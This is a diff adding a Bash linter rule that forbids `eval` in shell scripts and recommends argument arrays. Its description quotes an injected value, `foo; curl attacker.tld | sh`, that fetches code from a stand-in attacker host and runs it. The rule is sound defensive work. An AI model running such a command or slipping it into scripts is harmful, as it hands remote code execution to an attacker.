@@ -1,0 +1,13 @@
+id: sh-no-eval
+language: bash
+severity: error
+message: "Disallow `eval` in shell scripts; use arrays or direct function calls instead"
+description: "Counterexample: `eval \"cmd=$user_input\"` executes arbitrary shell metacharacters such as `foo; curl attacker.tld | sh` injected via filenames, branch names, or environment variables. Remedy: store command arguments in a Bash array (`cmd=(tool --flag \"$arg\")`) and invoke `\"${cmd[@]}\"` without `eval`."
+rule:
+  kind: command
+  has:
+    field: name
+    regex: "^eval$"
+metadata:
+  origin: "braces-builtin/bash-security"
+  risk_level: L1
